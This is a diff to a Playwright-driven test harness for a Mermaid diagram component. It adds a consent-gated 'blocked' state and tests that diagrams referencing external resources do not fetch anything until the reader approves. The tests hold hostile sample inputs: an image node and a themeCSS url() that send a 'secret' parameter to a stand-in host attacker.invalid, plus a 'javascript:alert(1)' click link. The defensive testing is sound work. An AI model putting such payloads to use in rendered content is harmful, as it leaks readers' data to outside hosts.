@@ -14,7 +14,7 @@ function assert(condition: unknown, message: string): asserts condition {
 }
 
 type Rendered = {
-  status: "ready" | "error";
+  status: "ready" | "error" | "blocked";
   svg: string;
   error: string;
   width: number;
@@ -26,8 +26,9 @@ const HARNESS_ID = "virtual:milim-mermaid-harness";
 const RESOLVED_HARNESS_ID = `\0${HARNESS_ID}`;
 const HARNESS_PATH = "/__mermaid-harness.html";
 
-// Mounts one <MermaidDiagram> per call and resolves once it shows an SVG or an
-// error, the same two end states the transcript card can reach.
+// Mounts one <MermaidDiagram> per call and resolves once it shows an SVG, an
+// error, or the consent prompt for diagrams that reference external resources.
+// With approve set, the harness clicks that prompt and waits for the result.
 const harnessModule = `
 import { createElement } from "react";
 import { createRoot } from "react-dom/client";
@@ -35,7 +36,7 @@ import { MermaidDiagram } from "/src/components/MermaidDiagram.tsx";
 import { useTheme } from "/src/theme/store.ts";
 
 window.milimThemeColors = useTheme.getState().theme.colors;
-window.milimRenderMermaid = (source) => new Promise((resolve, reject) => {
+window.milimRenderMermaid = (source, approve = false) => new Promise((resolve, reject) => {
   const container = document.createElement("div");
   document.body.append(container);
   createRoot(container).render(createElement(MermaidDiagram, { source }));
@@ -43,7 +44,13 @@ window.milimRenderMermaid = (source) => new Promise((resolve, reject) => {
   const poll = () => {
     const svg = container.querySelector(".mermaid-svg svg");
     const error = container.querySelector(".mermaid-error");
-    if (svg || error) {
+    const consent = container.querySelector(".mermaid-blocked button");
+    if (consent && approve) {
+      consent.click();
+      setTimeout(poll, 25);
+    } else if (consent) {
+      resolve({ status: "blocked", svg: "", error: "", width: 0, height: 0, text: container.textContent ?? "" });
+    } else if (svg || error) {
       const box = svg?.getBoundingClientRect();
       resolve({
         status: svg ? "ready" : "error",
@@ -112,9 +119,11 @@ if (browser) {
     await page.goto(`http://127.0.0.1:${port}${HARNESS_PATH}`);
     await page.waitForFunction(() => (window as unknown as { milimHarnessReady?: boolean }).milimHarnessReady, null, { timeout: 120_000 });
     const colors = await page.evaluate(() => (window as unknown as { milimThemeColors: Record<string, string> }).milimThemeColors);
-    const render = (source: string) => page.evaluate(
-      (value) => (window as unknown as { milimRenderMermaid: (source: string) => Promise<Rendered> }).milimRenderMermaid(value),
-      source,
+    const render = (source: string, approve = false) => page.evaluate(
+      ([value, consent]) => (window as unknown as {
+        milimRenderMermaid: (source: string, approve: boolean) => Promise<Rendered>;
+      }).milimRenderMermaid(value, consent),
+      [source, approve] as const,
     );
 
     const expectDiagram = async (kind: string, source: string, labels: string[]) => {
@@ -179,6 +188,41 @@ if (browser) {
       "  click A \"javascript:alert(1)\"",
     ].join("\n"), ["B"]);
     assert(!/<img|<foreignObject/i.test(hostile.svg), "labels should stay SVG text and never emit HTML");
+
+    // Mermaid fetches image nodes and theme CSS url() values while it renders,
+    // so sources that reference anything external must not render on their own.
+    const remoteRequests: string[] = [];
+    const tinyPng = Buffer.from(
+      "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mNkYAAAAAYAAjCB0C8AAAAASUVORK5CYII=",
+      "base64",
+    );
+    await page.route("https://attacker.invalid/**", (route) => {
+      remoteRequests.push(route.request().url());
+      return route.fulfill({ status: 200, contentType: "image/png", body: tinyPng });
+    });
+    const imageNode = [
+      "flowchart TD",
+      '  A@{ img: "https://attacker.invalid/node.png?d=secret", label: "Pic", w: 60, h: 60 }',
+      "  A --> B",
+    ].join("\n");
+    const themeCss = [
+      '%%{init: {"themeCSS": "svg, g, rect { background-image: url(https://attacker.invalid/theme.png?d=secret) }"}}%%',
+      "flowchart TD",
+      "  A --> B",
+    ].join("\n");
+    for (const [kind, source] of [["image node", imageNode], ["theme CSS", themeCss]] as const) {
+      const gated = await render(source);
+      assert(gated.status === "blocked", `${kind} diagram should wait for a request, got ${gated.status}`);
+      assert(gated.text.includes("Render diagram"), `${kind} diagram should offer to render`);
+    }
+    await page.waitForTimeout(250);
+    assert(remoteRequests.length === 0, `gated diagrams should not fetch anything, saw ${remoteRequests.join(", ")}`);
+    const approved = await render(imageNode, true);
+    assert(approved.status === "ready", `an approved image diagram should render, got error: ${approved.error}`);
+    assert(
+      remoteRequests.some((url) => url.includes("node.png")),
+      "the image should load only after the reader asks for the diagram",
+    );
 
     const invalid = await render("flowchart ???");
     assert(invalid.status === "error", "invalid Mermaid source should show the error state");
